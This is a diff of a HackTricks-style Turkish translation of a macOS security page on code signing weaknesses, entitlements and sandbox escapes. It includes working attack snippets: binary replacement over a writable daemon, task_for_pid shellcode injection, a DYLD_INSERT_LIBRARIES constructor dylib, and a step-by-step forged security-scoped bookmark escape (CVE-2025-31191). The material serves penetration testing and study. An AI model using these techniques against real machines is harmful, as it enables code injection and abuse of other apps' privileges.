@@ -1,34 +1,37 @@
-# macOS Code Signing Weaknesses & Sandbox Escapes
+# <span class="translation-source-anchor" id="macos-code-signing-weaknesses--sandbox-escapes"></span>macOS Kod İmzalama Zayıflıkları ve Sandbox Kaçışları
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Ad-Hoc Signed Binaries
+## <span class="translation-source-anchor" id="ad-hoc-signed-binaries"></span>Ad-Hoc İmzalı İkili Dosyalar
 
-### Temel Bilgiler
+### <span class="translation-source-anchor" id="basic-information"></span>Temel Bilgiler
 
-**Ad-hoc signing** (`CS_ADHOC`), **certificate chain** içermeyen bir code signature oluşturur. Yine de imzalanan code'u hash'lediğinden validation, modification işlemini tespit edebilir; ancak başka bir component'ın authenticate edebileceği bir developer identity sağlamaz. Executable'ı değiştirip yeniden sign etmek farklı bir CodeDirectory/CDHash üretir.<sup>[[1]](#references)[[4]](#references)</sup>
+**Ad-hoc imzalama** (`CS_ADHOC`), **sertifika zinciri olmayan** bir kod imzası oluşturur. İmzalanmış kodun hash’ini yine de hesaplar; böylece doğrulama değişiklikleri tespit edebilir, ancak başka bir bileşenin kimliğini doğrulayabileceği bir geliştirici kimliği sağlamaz. Yürütülebilir dosyanın değiştirilip yeniden imzalanması farklı bir CodeDirectory/CDHash üretir.<sup>[[1]](#references)[[4]](#references)</sup>
 
-Apple Silicon Mac'lerde tüm executable'lar en az bir ad-hoc signature gerektirir. Bu nedenle birçok development tool'unda, Homebrew package'ında ve third-party utility'de ad-hoc signature bulabilirsiniz.
+Apple Silicon Mac’lerde tüm yürütülebilir dosyalar en azından ad-hoc imza gerektirir. Bu nedenle birçok geliştirme aracında, Homebrew paketinde ve üçüncü taraf yardımcı programda ad-hoc imzalarla karşılaşırsınız.
 
-### Bunun Önemi
+### <span class="translation-source-anchor" id="why-this-matters"></span>Bunun Önemi
 
-- **Doğrulanabilir signer identity yoktur** — yalnızca bir path'i, ad-hoc status'u veya pinlenmemiş bir identifier'ı kabul eden kontroller, binary'yi kimin ürettiğini belirleyemez.
-- **Privileged position**'lardaki third-party ad-hoc binary'ler (FDA, daemon'lar, helper'lar), file'ları veya bir parent directory'leri writable olduğunda yüksek öncelikli target'lardır.
-- CDHash, designated-requirement veya requirement-backed TCC check'leri replacement işlemini **tespit eder**. Path-based policy bunu yapmayabilir; re-signing sonrasında grant'in geçerliliğini koruduğunu varsaymak yerine gerçek requirement'ı inceleyin ve grant'i yeniden test edin.
+- **Doğrulanabilir imzalayan kimliği yoktur** — yalnızca bir yolu, ad-hoc durumunu veya sabitlenmemiş bir tanımlayıcıyı kabul eden denetimler, ikili dosyayı kimin ürettiğini belirleyemez.
+- **Ayrıcalıklı konumlardaki** (FDA, daemon’lar, yardımcılar) üçüncü taraf ad-hoc ikili dosyaları, dosyaları veya üst dizinleri yazılabilir olduğunda öncelikli hedeflerdir.
+- CDHash, belirlenmiş gereksinim veya gereksinime dayalı bir TCC denetimi değiştirme işlemini **fark eder**. Yol tabanlı bir ilke fark etmeyebilir; yeniden imzalama sonrasında iznin geçerliliğini koruduğunu varsaymak yerine gerçek gereksinimi inceleyin ve izni yeniden test edin.
 
-### Keşif
+### <span class="translation-source-anchor" id="discovery"></span>Keşif
+
 ```bash
 # Find ad-hoc signed binaries
 find /usr/local /opt /Applications -type f -perm +111 -exec sh -c '
-flags=$(codesign -dvv "{}" 2>&1 | grep "CodeDirectory flags")
-echo "$flags" | grep -q "adhoc" && echo "AD-HOC: {}"
+  flags=$(codesign -dvv "{}" 2>&1 | grep "CodeDirectory flags")
+  echo "$flags" | grep -q "adhoc" && echo "AD-HOC: {}"
 ' \; 2>/dev/null
 
 # Check a specific binary
 codesign -dv --verbose=4 /path/to/binary 2>&1 | grep -E "Signature|flags|Authority"
 # Ad-hoc shows: "Signature=adhoc" and no Authority lines
 ```
-### Attack: Binary Replacement
+
+### <span class="translation-source-anchor" id="attack-binary-replacement"></span>Saldırı: İkili Dosyanın Değiştirilmesi
+
 ```bash
 # If an ad-hoc signed daemon binary is in a writable location:
 # 1. Check the binary's current capabilities
@@ -36,7 +39,7 @@ codesign -d --entitlements - /path/to/target 2>&1
 
 # 2. Note its TCC grants in the database
 sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db \
-"SELECT service, auth_value FROM access WHERE client LIKE '%target%';"
+  "SELECT service, auth_value FROM access WHERE client LIKE '%target%';"
 
 # 3. Replace the binary (if location is writable)
 cp /tmp/malicious-binary /path/to/target
@@ -47,24 +50,26 @@ codesign -s - /path/to/target
 # 5. Relaunch and verify the effective grant. It survives only when the
 #    authorization is path-based (or otherwise does not pin the old CDHash).
 ```
+
 ---
 
-## Debuggable Processes (get-task-allow)
+## <span class="translation-source-anchor" id="debuggable-processes-get-task-allow"></span>Hata Ayıklanabilir Süreçler (get-task-allow)
 
-### Temel Bilgiler
+### <span class="translation-source-anchor" id="basic-information-1"></span>Temel Bilgiler
 
-**`com.apple.security.get-task-allow`** entitlement'ı (veya `CS_GET_TASK_ALLOW` flag'i), Hardened Runtime normalde bunu engelleyecek olsa bile, yetkili bir debugger'ın process task port'unu almasına izin verir. Başarılı bir debugger memory okuyabilir, register'ları değiştirebilir, code inject edebilir ve execution'ı kontrol edebilir.<sup>[[3]](#references)</sup>
+**`com.apple.security.get-task-allow`** yetkisi (veya `CS_GET_TASK_ALLOW` bayrağı), Hardened Runtime normalde bunu engelleyecek olsa bile, yetkili bir hata ayıklayıcının süreç görev portunu almasına izin verir. Başarılı bir hata ayıklayıcı belleği okuyabilir, yazmaçları değiştirebilir, kod enjekte edebilir ve yürütmeyi denetleyebilir.<sup>[[3]](#references)</sup>
 
-Bu yalnızca **development build'leri** için tasarlanmıştır. Ancak bazı third-party binary'ler bu entitlement ile production ortamına gönderilir.
+Bu, **yalnızca geliştirme derlemeleri** için tasarlanmıştır. Ancak bazı üçüncü taraf ikili dosyaları bu yetkiyle üretime sunulur.
 
 > [!CAUTION]
-> `get-task-allow` içeren bir production binary'si güçlü bir exploitation primitive'idir. `taskgated`, caller identity, sandboxing, debugger entitlements ve Developer Tools authorization, belirli bir client'ın task port'unu alıp alamayacağını hâlâ etkiler; hem `lldb`/`debugserver` hem de hedeflenen injector ile test edin. Attachment başarılı olduğunda, inject edilen code hedefin entitlements'ı, TCC grant'leri ve security context'i ile çalışır.
+> `get-task-allow` içeren bir üretim ikili dosyası, istismar için güçlü bir araçtır. `taskgated`, çağıranın kimliği, sandbox, hata ayıklayıcı yetkileri ve Developer Tools yetkilendirmesi, belirli bir istemcinin görev portunu alıp alamayacağını hâlâ etkiler; hem `lldb`/`debugserver` hem de hedeflenen enjektörle test edin. Bağlantı kurulduğunda, enjekte edilen kod hedefin yetkileri, TCC izinleri ve güvenlik bağlamıyla çalışır.
 
-### Discovery
+### <span class="translation-source-anchor" id="discovery-1"></span>Keşif
+
 ```bash
 # Find debuggable binaries
 find /Applications /usr/local -type f -perm +111 -exec sh -c '
-codesign -d --entitlements - "{}" 2>&1 | grep -q "get-task-allow.*true" && echo "DEBUGGABLE: {}"
+  codesign -d --entitlements - "{}" 2>&1 | grep -q "get-task-allow.*true" && echo "DEBUGGABLE: {}"
 ' \; 2>/dev/null
 
 # Using the scanner
@@ -75,7 +80,9 @@ JOIN capabilities c ON ec.capability_id = c.id
 WHERE c.name = 'get_task_allow_signature'
 ORDER BY e.privileged DESC;"
 ```
-### Saldırı: Task Port Injection
+
+### <span class="translation-source-anchor" id="saldırı-task-port-injection"></span><span class="translation-source-anchor" id="attack-task-port-injection"></span>Saldırı: Görev Portu Enjeksiyonu
+
 ```c
 #include <mach/mach.h>
 #include <mach/mach_vm.h>
@@ -85,45 +92,47 @@ mach_port_t task;
 kern_return_t kr = task_for_pid(mach_task_self(), target_pid, &task);
 
 if (kr == KERN_SUCCESS) {
-// Allocate memory in target process
-mach_vm_address_t addr = 0;
-mach_vm_allocate(task, &addr, shellcode_size, VM_FLAGS_ANYWHERE);
-
-// Write shellcode into target
-mach_vm_write(task, addr, (vm_offset_t)shellcode, shellcode_size);
-
-// Make it executable
-mach_vm_protect(task, addr, shellcode_size, FALSE,
-VM_PROT_READ | VM_PROT_EXECUTE);
-
-// Create a remote thread to execute the shellcode
-// The shellcode runs with ALL of the target's entitlements and TCC grants
+    // Allocate memory in target process
+    mach_vm_address_t addr = 0;
+    mach_vm_allocate(task, &addr, shellcode_size, VM_FLAGS_ANYWHERE);
+    
+    // Write shellcode into target
+    mach_vm_write(task, addr, (vm_offset_t)shellcode, shellcode_size);
+    
+    // Make it executable
+    mach_vm_protect(task, addr, shellcode_size, FALSE,
+                    VM_PROT_READ | VM_PROT_EXECUTE);
+    
+    // Create a remote thread to execute the shellcode
+    // The shellcode runs with ALL of the target's entitlements and TCC grants
 }
 ```
+
 ---
 
-## Library Validation Yok + DYLD Environment
+## <span class="translation-source-anchor" id="library-validation-yok--dyld-environment"></span><span class="translation-source-anchor" id="no-library-validation--dyld-environment"></span>Kitaplık Doğrulaması Yok + DYLD Ortamı
 
-### Runtime Library-Validation Clearing
+### <span class="translation-source-anchor" id="runtime-library-validation-clearing"></span>Çalışma Zamanında Kitaplık Doğrulamasını Temizleme
 
-Private entitlement **`com.apple.private.security.clear-library-validation`**, process başlatılırken library validation'ı devre dışı bırakmaz. Bunun yerine process'in çalışma zamanında kendisi üzerinde `csops(..., CS_OPS_CLEAR_LV, ...)` çağırmasına izin verir. XNU, çağıran taraf entitlement'a sahip olduğu ve handler'ın ek kontrollerini karşıladığı sürece `CS_REQUIRE_LV | CS_FORCED_LV` bayraklarını temizler. Sonuç olarak bir process, yalnızca library validation'ı temizleyen code path'e ulaştıktan sonra uygulanabilir bir library-injection hedefi haline gelebilir.<sup>[[4]](#references)[[5]](#references)</sup>
+Özel yetki **`com.apple.private.security.clear-library-validation`**, süreç başlatılırken kitaplık doğrulamasını devre dışı bırakmaz. Bunun yerine, sürecin çalışma zamanında kendi üzerinde `csops(..., CS_OPS_CLEAR_LV, ...)` çağrısı yapmasına izin verir. XNU, çağıran bu yetkiye sahip olduğu ve işleyicinin ek denetimlerini karşıladığı takdirde `CS_REQUIRE_LV | CS_FORCED_LV` bayraklarını temizler. Sonuç olarak bir süreç, ancak kitaplık doğrulamasını temizleyen kod yoluna ulaştıktan sonra kitaplık enjeksiyonu için uygun bir hedef hâline gelebilir.<sup>[[4]](#references)[[5]](#references)</sup>
 
-### The Deadly Combination
+### <span class="translation-source-anchor" id="the-deadly-combination"></span>Tehlikeli Birleşim
 
-Bir binary şu ikisine de sahip olduğunda:<sup>[[3]](#references)</sup>
-- `com.apple.security.cs.disable-library-validation` (herhangi bir dylib'i yükler)
-- `com.apple.security.cs.allow-dyld-environment-variables` (DYLD env vars'larını kabul eder)
+Bir ikili dosyada aşağıdakilerin **ikisi de** varsa:<sup>[[3]](#references)</sup>
+- `com.apple.security.cs.disable-library-validation` (herhangi bir dylib yükler)
+- `com.apple.security.cs.allow-dyld-environment-variables` (DYLD ortam değişkenlerini kabul eder)
 
-Bu, yüksek değerli bir code-injection kombinasyonudur; çünkü Hardened Runtime hem güvenilmeyen library'ye hem de DYLD environment variable'a izin verir. Launch context yine de DYLD variables'larını temizleyebilir (örneğin protected veya privileged execution path'lerinde), bu nedenle entitlement çiftini koşulsuz kabul etmek yerine exact invocation'ı doğrulayın.
+Bu, kod enjeksiyonu açısından yüksek değerli bir birleşimdir; çünkü Hardened Runtime hem güvenilmeyen kitaplığa hem de DYLD ortam değişkenine izin verir. Başlatma bağlamı yine de DYLD değişkenlerini temizleyebilir (örneğin, korumalı veya ayrıcalıklı yürütme yollarında); bu nedenle, bu yetki çiftini koşulsuz kabul etmek yerine tam çağrıyı doğrulayın.
 
-### Discovery
+### <span class="translation-source-anchor" id="discovery-2"></span>Keşif
+
 ```bash
 # Find binaries with the deadly combo
 find /Applications -type f -perm +111 -exec sh -c '
-ents=$(codesign -d --entitlements - "{}" 2>&1)
-echo "$ents" | grep -q "disable-library-validation.*true" && \
-echo "$ents" | grep -q "allow-dyld-environment.*true" && \
-echo "INJECTABLE: {}"
+  ents=$(codesign -d --entitlements - "{}" 2>&1)
+  echo "$ents" | grep -q "disable-library-validation.*true" && \
+  echo "$ents" | grep -q "allow-dyld-environment.*true" && \
+  echo "INJECTABLE: {}"
 ' \; 2>/dev/null
 
 # Using the scanner (both flags)
@@ -132,7 +141,9 @@ SELECT path, privileged, tccPermsStr FROM executables
 WHERE noLibVal = 1 AND allowDyldEnv = 1
 ORDER BY privileged DESC;"
 ```
-### Saldırı: DYLD_INSERT_LIBRARIES Injection
+
+### <span class="translation-source-anchor" id="saldırı-dyld_insert_libraries-injection"></span><span class="translation-source-anchor" id="attack-dyld_insert_libraries-injection"></span>Saldırı: DYLD_INSERT_LIBRARIES Enjeksiyonu
+
 ```bash
 # 1. Create the injection dylib
 cat > /tmp/inject.c << 'EOF'
@@ -142,19 +153,19 @@ cat > /tmp/inject.c << 'EOF'
 
 __attribute__((constructor))
 void injected(void) {
-// This runs BEFORE main() in the target's process
-// We inherit ALL of the target's:
-// - Entitlements
-// - TCC grants (camera, mic, FDA, etc.)
-// - Sandbox exceptions
-// - Mach port rights
-
-FILE *f = fopen("/tmp/injected_proof.txt", "w");
-fprintf(f, "Running as PID %d with target's privileges\n", getpid());
-fclose(f);
-
-// Example: if target has camera TCC, we can now capture video
-// Example: if target has FDA, we can read any file
+    // This runs BEFORE main() in the target's process
+    // We inherit ALL of the target's:
+    // - Entitlements
+    // - TCC grants (camera, mic, FDA, etc.)
+    // - Sandbox exceptions
+    // - Mach port rights
+    
+    FILE *f = fopen("/tmp/injected_proof.txt", "w");
+    fprintf(f, "Running as PID %d with target's privileges\n", getpid());
+    fclose(f);
+    
+    // Example: if target has camera TCC, we can now capture video
+    // Example: if target has FDA, we can read any file
 }
 EOF
 
@@ -167,61 +178,67 @@ DYLD_INSERT_LIBRARIES=/tmp/inject.dylib /path/to/noLibVal-dyldEnv-binary
 # 4. Verify injection
 cat /tmp/injected_proof.txt
 ```
+
 ---
 
-## Sandbox Geçici İstisnaları
+## <span class="translation-source-anchor" id="sandbox-geçici-istisnaları"></span><span class="translation-source-anchor" id="sandbox-temporary-exceptions"></span>Sandbox İçin Geçici İstisnalar
 
-### Sandbox'u Nasıl Zayıflatırlar
+### <span class="translation-source-anchor" id="sandboxu-nasıl-zayıflatırlar"></span><span class="translation-source-anchor" id="how-they-weaken-the-sandbox"></span>Sandbox'ı Nasıl Zayıflatırlar
 
-Sandbox geçici istisnaları (`com.apple.security.temporary-exception.*`), App Sandbox'ta açıklar oluşturur:<sup>[[2]](#references)</sup>
+Sandbox için geçici istisnalar (`com.apple.security.temporary-exception.*`), App Sandbox'ta delikler açar:<sup>[[2]](#references)</sup>
 
-| İstisna | İzin Verdiği İşlem |
+| İstisna | İzin Verdiği Şey |
 |---|---|
 | `temporary-exception.mach-lookup.global-name` | Sistem genelindeki XPC/Mach servislerine bağlanma |
-| `temporary-exception.files.absolute-path.read-write` | App container dışındaki dosyaları okuma/yazma |
-| `temporary-exception.iokit-user-client-class` | IOKit user-client bağlantıları açma |
+| `temporary-exception.files.absolute-path.read-write` | Uygulama kapsayıcısının dışındaki dosyaları okuma/yazma |
+| `temporary-exception.iokit-user-client-class` | IOKit kullanıcı-istemci bağlantıları açma |
 | `temporary-exception.shared-preference.read-only` | Diğer uygulamaların tercihlerini okuma |
-| `temporary-exception.files.home-relative-path.read-write` | `~` ile ilişkili path'lere erişme |
+| `temporary-exception.files.home-relative-path.read-write` | `~` konumuna göreli yolları kullanma |
 
-### Mach-Lookup İstisnaları = Sandbox Escape Primitive
+### <span class="translation-source-anchor" id="mach-lookup-istisnaları--sandbox-escape-primitive"></span><span class="translation-source-anchor" id="mach-lookup-exceptions--sandbox-escape-primitive"></span>Mach-Lookup İstisnaları = Sandbox'tan Kaçış Primitifi
 
-En tehlikeli istisna **mach-lookup**'tır — Sandbox içindeki bir uygulamanın privileged daemon'larla iletişim kurmasına izin verir:
+En tehlikeli istisna **mach-lookup**'tır — sandbox'a alınmış bir uygulamanın ayrıcalıklı daemon'larla iletişim kurmasına olanak tanır:
+
 ```bash
 # Find apps with mach-lookup exceptions
 find /Applications -name "*.app" -exec sh -c '
-binary="$1/Contents/MacOS/$(defaults read "$1/Contents/Info.plist" CFBundleExecutable 2>/dev/null)"
-[ -f "$binary" ] && {
-ents=$(codesign -d --entitlements - "$binary" 2>&1)
-echo "$ents" | grep -q "mach-lookup" && {
-count=$(echo "$ents" | grep -c "mach-lookup")
-echo "[$count exceptions] $(basename "$1")"
-}
-}
+  binary="$1/Contents/MacOS/$(defaults read "$1/Contents/Info.plist" CFBundleExecutable 2>/dev/null)"
+  [ -f "$binary" ] && {
+    ents=$(codesign -d --entitlements - "$binary" 2>&1)
+    echo "$ents" | grep -q "mach-lookup" && {
+      count=$(echo "$ents" | grep -c "mach-lookup")
+      echo "[$count exceptions] $(basename "$1")"
+    }
+  }
 ' _ {} \; 2>/dev/null | sort -rn
 ```
-### Saldırı: Sandbox Escape via Mach-Lookup
+
+### <span class="translation-source-anchor" id="saldırı-sandbox-escape-via-mach-lookup"></span><span class="translation-source-anchor" id="attack-sandbox-escape-via-mach-lookup"></span>Saldırı: Mach-Lookup ile Sandbox'tan Kaçış
+
 ```
 1. Compromise sandboxed app (renderer exploit, malicious document, etc.)
 2. Read entitlements to discover mach-lookup exceptions
 3. For each reachable service:
-a. Connect via NSXPCConnection
-b. Discover the service's protocol (class-dump, strings)
-c. Fuzz each exposed method
+   a. Connect via NSXPCConnection
+   b. Discover the service's protocol (class-dump, strings)
+   c. Fuzz each exposed method
 4. Find a vulnerability in a privileged daemon
 5. Exploit → code execution in the daemon's context (outside sandbox)
 ```
+
 ---
 
-## Code-Signing Checks Are Not XPC Client Integrity
+## <span class="translation-source-anchor" id="code-signing-checks-are-not-xpc-client-integrity"></span>Kod İmzalama Denetimleri XPC İstemci Bütünlüğü Anlamına Gelmez
 
-An XPC service may authenticate a connection by extracting code-signing state from its audit token and accepting an Apple **platform binary** or a client carrying `CS_REQUIRE_LV`/`CS_FORCED_LV`. These tests describe the executable and selected process flags; they do not prove that the current address space contains only trusted code. ImageCapture services üzerinde yapılan araştırmalar, `/bin/ls` gibi injection yapılabilen bir Apple binary'sinin `DYLD_INSERT_LIBRARIES` üzerinden saldırganın dylib'ini yükleyebildiğini ve ardından platform client olarak bağlanabildiğini gösterdi. Library-validation flag'leri için yapılan takip kontrolü de Apple, macOS 15'te service'in kendi private authorization entitlement'ını gerektirmesini sağlayana kadar bypass edilebildi.<sup>[[6]](#references)</sup>
+Bir XPC hizmeti, denetim belirtecinden kod imzalama durumunu çıkararak ve bir Apple **platform ikilisini** veya `CS_REQUIRE_LV`/`CS_FORCED_LV` taşıyan bir istemciyi kabul ederek bağlantının kimliğini doğrulayabilir. Bu testler, yürütülebilir dosyayı ve seçili süreç bayraklarını tanımlar; geçerli adres alanının yalnızca güvenilir kod içerdiğini kanıtlamaz. ImageCapture hizmetlerine yönelik araştırmalar, `/bin/ls` gibi enjeksiyona açık bir Apple ikilisinin `DYLD_INSERT_LIBRARIES` aracılığıyla saldırganın dylib’ini yükleyip ardından platform istemcisi olarak bağlanabildiğini gösterdi. Kütüphane doğrulama bayraklarına yönelik bir takip denetimi de Apple, macOS 15’te hizmetin özel yetkilendirme yetkisini zorunlu kılacak şekilde değişiklik yapmadan önce atlatıldı.<sup>[[6]](#references)</sup>
 
-### Offensive Audit Workflow
+### <span class="translation-source-anchor" id="offensive-audit-workflow"></span>Ofansif Denetim İş Akışı
 
-1. `listener:shouldAcceptNewConnection:` (veya eşdeğer düşük seviyeli XPC handler'ı) reverse edin ve yalnızca `isPlatformBinary`, `kSecCodeInfoFlags`, `CS_PLATFORM_BINARY`, `CS_REQUIRE_LV` veya `CS_FORCED_LV` değerlerine dayalı kararları belirleyin.
-2. Protokolü konuşabilen Apple-signed client'ları enumerate edin, ardından Hardened Runtime ve entitlement'ları inceleyin. Tek başına bir platform signature, DYLD injection'ın engellendiğine dair kanıt değildir.
-3. Adayı **target macOS build** üzerinde test edin. Bir constructor dylib yüklenirse service connection'ını bu constructor içinden kurun; böylece audit token, kabul edilen platform process'ine ait olur.
-4. Her vendor patch'ini yeniden test edin: aynı authorization kararına başka bir mutable process-status flag'i eklemek confused-deputy primitive'ini ortadan kaldırmayabilir.
+1. `listener:shouldAcceptNewConnection:` (veya eşdeğer düşük seviyeli XPC işleyicisini) tersine mühendislikle inceleyin ve yalnızca `isPlatformBinary`, `kSecCodeInfoFlags`, `CS_PLATFORM_BINARY`, `CS_REQUIRE_LV` veya `CS_FORCED_LV` temelinde verilen kararları belirleyin.
+2. Protokolü konuşabilen Apple imzalı istemcileri sıralayın, ardından Hardened Runtime’ı ve yetkileri inceleyin. Tek başına bir platform imzası, DYLD enjeksiyonunun engellendiğinin kanıtı değildir.
+3. Adayı **hedef macOS derlemesinde** test edin. Bir kurucu dylib yükleniyorsa, denetim belirtecinin kabul edilen platform sürecine ait olması için hizmet bağlantısını bu kurucudan gerçekleştirin.
+4. Her satıcı yamasını yeniden test edin: aynı yetkilendirme kararına başka bir değiştirilebilir süreç durumu bayrağı eklemek, confused-deputy ilkelini ortadan kaldırmayabilir.
+
 ```bash
 # Static triage of the intended client
 codesign -dv --verbose=4 /bin/ls 2>&1 | grep -E 'flags=|Runtime Version|TeamIdentifier'
@@ -230,73 +247,77 @@ codesign -d --entitlements :- /bin/ls 2>/dev/null | plutil -p -
 # Dynamic check using the constructor dylib created earlier in this page
 DYLD_PRINT_LIBRARIES=1 DYLD_INSERT_LIBRARIES=/tmp/inject.dylib /bin/ls
 ```
+
 > [!NOTE]
-> DYLD davranışı, AMFI policy ve service-side kontrolleri macOS sürümleri arasında değişir. Fully patched bir host'a karşı başarısızlık, aynı chain'in vulnerable release'te de başarısız olduğunu göstermez.
+> DYLD davranışı, AMFI politikası ve servis tarafındaki kontroller macOS sürümleri arasında değişir. Tamamen güncellenmiş bir ana bilgisayarda başarısız olması, aynı zincirin güvenlik açığı bulunan sürümde de başarısız olduğunu kanıtlamaz.
 
 ---
 
-## Security-Scoped Bookmark Forgery (CVE-2025-31191)
+## <span class="translation-source-anchor" id="security-scoped-bookmark-forgery-cve-2025-31191"></span>Güvenlik Kapsamlı Yer İmi Sahteciliği (CVE-2025-31191)
 
-Security-scoped bookmarks, bir kullanıcının dosya seçimini launch'lar arasında korur. Bir sandbox extension boot-bound olduğundan, `ScopedBookmarkAgent` bunu doğrular ve uzun ömürlü, HMAC-authenticated bir bookmark oluşturur; uygulama daha sonra bu bookmark'ı sunduğunda agent bunu doğrular ve yeni bir sandbox extension verir. Signing secret, login keychain'de saklanır ve bundle identifier kullanılarak app başına bir key türetilir.<sup>[[7]](#references)</sup>
+Güvenlik kapsamlı yer imleri, kullanıcının dosya seçimini sonraki uygulama başlatmalarında da korur. Bir sandbox uzantısı önyüklemeye bağlı olduğundan, `ScopedBookmarkAgent` bu uzantıyı doğrular ve uzun ömürlü, HMAC ile kimliği doğrulanmış bir yer imi oluşturur; uygulama daha sonra bu yer imini sunduğunda aracı yer imini doğrular ve yeni bir sandbox uzantısı verir. İmzalama sırrı giriş anahtar zincirinde saklanır ve paket tanımlayıcısı kullanılarak uygulamaya özgü bir anahtar türetilir.<sup>[[7]](#references)</sup>
 
-Etkilenen sistemlerde keychain ACL, untrusted bir process'in `com.apple.scopedbookmarksagent.xpc` secret'ını **okumasını** engelliyor ancak silmesini engellemiyordu. Compromised sandboxed bir app, item'ı bilinen bir secret ve attacker-controlled ACL ile değiştirebilir, app-specific HMAC key'i türetebilir, writable container bookmark plist'inde entry'ler forge edebilir ve `ScopedBookmarkAgent`'dan bunları file-access extension'larıyla exchange etmesini isteyebilirdi. Bu durum, security-scoped bookmark kullanan herhangi bir sandboxed application'ı ek bir file-picker interaction olmadan potential arbitrary-file-access sandbox escape haline getiriyordu. Apple, sorunu 31 Mart 2025 security update'lerinde düzeltti.<sup>[[7]](#references)</sup>
+Etkilenen sistemlerde anahtar zinciri ACL’si, güvenilmeyen bir işlemin `com.apple.scopedbookmarksagent.xpc` sırrını **okumasını** engelliyor, ancak silmesini engellemiyordu. Ele geçirilmiş sandbox’lı bir uygulama, öğeyi bilinen bir sır ve saldırganın kontrolündeki bir ACL ile değiştirebilir, uygulamaya özgü HMAC anahtarını türetebilir, yazılabilir kapsayıcı yer imi plist’inde sahte girdiler oluşturabilir ve `ScopedBookmarkAgent`’tan bunları dosya erişim uzantılarına dönüştürmesini isteyebilirdi. Böylece güvenlik kapsamlı yer imleri kullanan her sandbox’lı uygulama, ek bir dosya seçici etkileşimi olmadan keyfî dosyalara erişim sağlayabilecek olası bir sandbox kaçışına dönüşüyordu. Apple, sorunu 31 Mart 2025 tarihli güvenlik güncellemelerinde düzeltti.<sup>[[7]](#references)</sup>
 
-### Triage and Attack Chain
+### <span class="translation-source-anchor" id="triage-and-attack-chain"></span>Triage ve Saldırı Zinciri
+
 ```bash
 APP=/Applications/Target.app
 BIN="$APP/Contents/MacOS/$(/usr/libexec/PlistBuddy -c 'Print :CFBundleExecutable' \
-"$APP/Contents/Info.plist")"
+  "$APP/Contents/Info.plist")"
 
 # Identify apps that can persist app- or document-scoped file access
 codesign -d --entitlements :- "$BIN" 2>/dev/null | plutil -p - | \
-grep -E 'com.apple.security.files.bookmarks.(app|document)-scope'
+  grep -E 'com.apple.security.files.bookmarks.(app|document)-scope'
 
 # Locate app-managed bookmark stores; names and schemas are application-specific
 find "$HOME/Library/Containers" -type f \
-\( -iname '*securebookmark*.plist' -o -iname '*securebookmarks*.plist' \) 2>/dev/null
+  \( -iname '*securebookmark*.plist' -o -iname '*securebookmarks*.plist' \) 2>/dev/null
 
 # Inspect metadata for the agent's generic-password item (normally not its secret)
 security find-generic-password -s com.apple.scopedbookmarksagent.xpc
 ```
-Savunmasız bir host üzerindeki exploitation sequence şöyledir:
 
-1. Persistent scoped bookmarks kullanan sandboxed bir app içinde code execution elde edin.
-2. Agent'ın keychain signing item'ını bilinen bir secret ve permissive ACL ile değiştirin.
-3. `HMAC-SHA256(key=known_secret, data=bundle_id)` hesaplayın ve app'in yazılabilir bookmark store'unda kullanışlı bir path için bookmark forge edin.
-4. Uygulamanın normal bookmark-resolution path'ini tetikleyerek `ScopedBookmarkAgent`'ın bir sandbox extension döndürmesini sağlayın.
-5. Yeni file access'i kullanarak, ilgili user için erişilebilir olan sandbox dışı bir execution veya data target'ını üzerine yazarak değiştirin.
+Güvenlik açığı bulunan bir ana makinedeki istismar sırası şöyledir:
 
-Bu, **patched-version technique**'tir: trust boundary'yi anlamak ve patch uygulanmamış sistemleri değerlendirmek için kullanın; mevcut sürümler hakkında bir varsayım olarak kullanmayın. Güncel testing için bookmark parsing, identity binding, keychain-item lifecycle ve agent çevresindeki confused-deputy davranışına odaklanın.
+1. Kalıcı kapsamlı yer işaretleri kullanan korumalı bir uygulamanın içinde kod yürütme elde edin.
+2. Aracının keychain imzalama öğesini bilinen bir sır ve izin verici bir ACL ile değiştirin.
+3. `HMAC-SHA256(key=known_secret, data=bundle_id)` hesaplayın ve uygulamanın yazılabilir yer işareti deposunda kullanışlı bir yol için sahte bir yer işareti oluşturun.
+4. Uygulamanın normal yer işareti çözümleme yolunu tetikleyin; böylece `ScopedBookmarkAgent` bir sandbox uzantısı döndürür.
+5. Yeni dosya erişimini kullanarak, bu kullanıcının erişebildiği sandbox dışı bir yürütme veya veri hedefinin üzerine yazın.
+
+Bu, **yamalanmış sürüm tekniğidir**: Güven sınırını anlamak ve yamalanmamış sistemleri değerlendirmek için kullanın; güncel sürümlerde bulunduğunu varsaymayın. Güncel testlerde, yer işareti ayrıştırmaya, kimlik bağlamaya, keychain öğelerinin yaşam döngüsüne ve aracının etrafındaki confused-deputy davranışına odaklanın.
 
 ---
 
-## Private Apple Entitlements
+## <span class="translation-source-anchor" id="private-apple-entitlements"></span>Özel Apple Yetkilendirmeleri
 
-### Bunlar Nedir
+### <span class="translation-source-anchor" id="what-they-are"></span>Bunlar Nedir?
 
-`com.apple.private.*` ile başlayan Entitlements, üçüncü taraf geliştiricilere belgelenmeyen veya sunulmayan **Apple-internal APIs**'lerine erişim sağlar. Private Entitlements içeren üçüncü taraf binary'ler bunları enterprise cert, MDM veya App Store dışı distribution yoluyla elde etti.
+`com.apple.private.*` önekiyle başlayan yetkilendirmeler, belgelenmemiş veya üçüncü taraf geliştiricilere sunulmayan **Apple içi API’lere** erişim sağlar. Özel yetkilendirmelere sahip üçüncü taraf ikililer, bunları kurumsal sertifika, MDM veya App Store dışı dağıtım yoluyla edinmiştir.
 
-### Tehlikeli Private Entitlements
+### <span class="translation-source-anchor" id="tehlikeli-private-entitlements"></span><span class="translation-source-anchor" id="dangerous-private-entitlements"></span>Tehlikeli Özel Yetkilendirmeler
 
-| Entitlement | Capability |
+| Yetkilendirme | Yetenek |
 |---|---|
-| `com.apple.private.tcc.manager` | Tam TCC database read/write |
-| `com.apple.private.tcc.allow` | Belirli TCC service'lerine erişim |
+| `com.apple.private.tcc.manager` | TCC veritabanının tamamını okuma/yazma |
+| `com.apple.private.tcc.allow` | Belirli TCC hizmetlerine erişim |
 | `com.apple.private.security.no-sandbox` | Sandbox olmadan çalıştırma |
-| `com.apple.private.iokit` | Doğrudan IOKit driver erişimi |
-| `com.apple.private.kernel.\*` | Kernel interface erişimi |
-| `com.apple.private.xpc.launchd.job-label` | launchd job'larını register/manage etme |
-| `com.apple.rootless.install` | SIP tarafından korunan path'lere yazma |
+| `com.apple.private.iokit` | IOKit sürücülerine doğrudan erişim |
+| `com.apple.private.kernel.\*` | Kernel arayüzüne erişim |
